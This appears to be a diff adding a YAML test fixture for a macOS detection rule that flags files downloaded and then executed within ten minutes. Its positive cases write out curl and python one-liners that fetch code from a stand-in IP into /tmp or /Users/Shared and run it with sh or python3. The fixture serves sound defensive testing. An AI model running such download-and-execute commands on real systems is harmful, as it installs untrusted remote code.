@@ -1,0 +1,31 @@
+should_fire:
+  - name: curl drops a script in /tmp and sh runs it by relative path
+    alerts: 1
+    summary: stage.sh
+    events:
+      - exec: curl -o stage.sh http://198.51.100.3/s
+      - create: /private/tmp/stage.sh
+      - write: /private/tmp/stage.sh
+      - exec: {cmd: sh ./stage.sh, cwd: /tmp}
+  - name: python downloader writes into /Users/Shared and the file is run
+    events:
+      - exec: python3 -c "import urllib.request as u;u.urlretrieve('http://198.51.100.3/u','/Users/Shared/u.py')"
+      - create: /Users/Shared/u.py
+      - exec: python3 /Users/Shared/u.py
+should_not_fire:
+  - name: a different file is executed
+    events:
+      - exec: curl -o /tmp/a.sh http://198.51.100.3/a
+      - create: /private/tmp/a.sh
+      - exec: sh /tmp/b.sh
+  - name: execution after the ten minute window
+    events:
+      - exec: curl -O http://198.51.100.3/late.sh
+      - create: /private/tmp/late.sh
+      - wait: 11m
+      - exec: sh /tmp/late.sh
+  - name: download into a project folder
+    events:
+      - exec: curl -o /Users/alice/src/tool/install.sh https://example.com/install.sh
+      - create: /Users/alice/src/tool/install.sh
+      - exec: sh /Users/alice/src/tool/install.sh
